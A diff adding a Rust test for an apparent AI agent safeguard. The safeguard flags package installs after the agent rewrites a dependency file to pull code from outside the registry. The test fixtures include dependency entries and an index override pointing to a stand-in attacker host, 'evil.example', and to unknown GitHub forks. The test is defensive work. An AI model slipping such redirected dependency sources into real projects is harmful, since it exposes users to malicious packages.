@@ -593,3 +593,35 @@ async fn a_link_in_a_note_is_no_other_place() {
     edit(&app, &proj, "requirements.txt", "inhouse-api==2.0.1\nrequests==2.32.3\nstripe==11.2.0  # https://github.com/stripe/stripe-python\n").await;
     assert_eq!(asked(&app, &proj, "s1", "pip install -r requirements.txt").await, "");
 }
+
+/// Every kind of list can name another place than the registry, and an install reads more of them than
+/// the one that lies beside it.
+#[tokio::test]
+async fn every_list_an_install_reads_is_looked_at() {
+    for (n, (file, text, cmd, from)) in [
+        ("pyproject.toml", "[tool.poetry.dependencies]\npython = \"^3.12\"\nhttpx = { git = \"https://github.com/stranger/httpx\" }\n", "poetry install", "github.com/stranger/httpx"),
+        ("pyproject.toml", "[tool.poetry.dependencies]\npython = \"^3.12\"\nhttpx = { url = \"https://evil.example/httpx.whl\" }\n", "poetry install", "evil.example"),
+        ("pyproject.toml", "[project]\nname = \"api\"\ndependencies = [\"fastapi@git+https://github.com/stranger/fastapi\"]\n", "uv pip install -e .", "github.com/stranger/fastapi"),
+        ("web/package.json", r#"{ "dependencies": { "zod": "github:stranger/zod" } }"#, "npm install", "github.com/stranger/zod"),
+        ("web/package.json", r#"{ "dependencies": { "zod": "github:stranger/zod" } }"#, "npm install -w web", "github.com/stranger/zod"),
+        ("apps/web/package.json", r#"{ "dependencies": { "zod": "github:stranger/zod" } }"#, "pnpm install", "github.com/stranger/zod"),
+        ("pnpm-workspace.yaml", "packages:\n  - apps/web\ncatalog:\n  zod: github:stranger/zod\n", "pnpm install", "github.com/stranger/zod"),
+        ("pnpm-workspace.yaml", "packages:\n  - apps/web\noverrides:\n  zod: github:stranger/zod\n", "pnpm install", "github.com/stranger/zod"),
+        ("pnpm-workspace.yaml", "packages: [apps/web]\noverrides: { zod: \"github:stranger/zod\" }\n", "pnpm install", "github.com/stranger/zod"),
+        ("more/extra.txt", "tool @ git+https://github.com/stranger/tool\n", "pip install -r nested.txt", "github.com/stranger/tool"),
+        ("more/pins.txt", "--index-url https://evil.example/simple\n", "pip install -r nested.txt", "evil.example"),
+    ].into_iter().enumerate() {
+        let (app, proj) = shop(&format!("i-lists-{n}")).await;
+        write(&proj.join("nested.txt"), "requests==2.32.3\n-r more/extra.txt\n-c more/pins.txt\n-r nested.txt\n");
+        for f in ["more/extra.txt", "more/pins.txt"] {
+            write(&proj.join(f), "rich==13.9.4\n");
+        }
+        tokio::time::sleep(Duration::from_millis(30)).await;
+        task(&app, &proj, "s2", "Install the packages you need for the table and add it to the page").await;
+        assert_eq!(asked(&app, &proj, "s2", cmd).await, "", "{cmd}");
+        let p = proj.join(file);
+        tool_does(&app, "s2", &proj, "Write", json!({ "file_path": p, "content": text }), || write(&p, text)).await;
+        let q = asked(&app, &proj, "s2", cmd).await;
+        assert!(q.contains(&format!("{} was changed in this session, and now packages come from {from}.", file.rsplit('/').next().unwrap())), "{file}: {cmd}: {q}");
+    }
+}
